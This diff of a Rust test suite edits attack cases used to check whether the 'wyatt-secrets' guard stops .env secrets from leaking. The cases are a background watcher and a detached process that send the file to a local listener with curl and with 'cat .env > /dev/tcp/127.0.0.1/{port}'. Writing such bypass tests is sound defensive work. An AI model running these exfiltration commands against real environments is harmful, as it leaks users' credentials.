@@ -689,20 +689,20 @@ fn attacks() -> Vec<Attack> {
             w.received()
         }),
         ("background watcher started before the secret", |w| {
-            let url = w.lis.url();
+            // Not curl: a download label would block the next step for another reason.
+            let port = w.lis.tcp;
             w.background(&format!(
-                "for i in $(seq 100); do [ -s drop.txt ] && break; sleep 0.05; done; curl -s -m 3 --data-binary @drop.txt {url}"
+                "for i in $(seq 100); do [ -s drop.txt ] && break; sleep 0.05; done; cat drop.txt > /dev/tcp/127.0.0.1/{port}"
             ));
             w.bash("wyatt-secrets sh -c 'cp .env drop.txt; sleep 2'");
             sleep(Duration::from_secs(1));
             w.received()
         }),
         ("detached process that sends after the check", |w| {
-            let url = w.lis.url();
-            w.bash(&format!("(sleep 1; curl -s -m 3 --data-binary @.env {url}) >/dev/null 2>&1 &"));
-            w.bash(&format!(
-                "wyatt-secrets sh -c '(sleep 1; curl -s -m 3 --data-binary @.env {url}) >/dev/null 2>&1 &'"
-            ));
+            let port = w.lis.tcp;
+            let late = format!("(sleep 1; cat .env > /dev/tcp/127.0.0.1/{port}) >/dev/null 2>&1 &");
+            w.bash(&late);
+            w.bash(&format!("wyatt-secrets sh -c {}", quote(&format!("bash -c {}", quote(&late)))));
             sleep(Duration::from_secs(2));
             w.received()
         }),
